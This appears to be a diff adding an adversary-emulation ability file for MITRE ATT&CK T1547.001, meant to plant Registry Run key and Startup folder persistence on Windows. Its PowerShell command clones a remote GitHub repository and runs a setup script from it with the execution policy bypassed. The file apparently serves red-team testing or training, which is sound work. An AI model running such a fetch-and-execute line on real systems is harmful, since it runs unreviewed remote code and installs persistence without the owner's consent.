@@ -1,0 +1,16 @@
+id: t1547-001-registry-run-keys
+name: T1547.001 Registry Run Keys / Startup Folder Setup
+description: Plants Run key and Startup folder persistence entries for T1547.001
+tactic: persistence
+technique_id: T1547
+technique_name: Boot/Logon Autostart Execution
+sub_technique: "Registry Run Keys / Startup Folder"
+tag: "mitre"
+executors:
+  - name: psh
+    platform: windows
+    command: |
+      if (-not (Test-Path "C:\Temp\PE-challenges")) { git clone https://github.com/hacktifytechnologies/Persistence "C:\Temp\PE-challenges" } else { git -C "C:\Temp\PE-challenges" pull --quiet }
+      powershell -ExecutionPolicy Bypass -File "C:\Temp\PE-challenges\T1547.001-Registry_Run_Keys\setup.ps1"
+    payloads: []
+    parsers: []
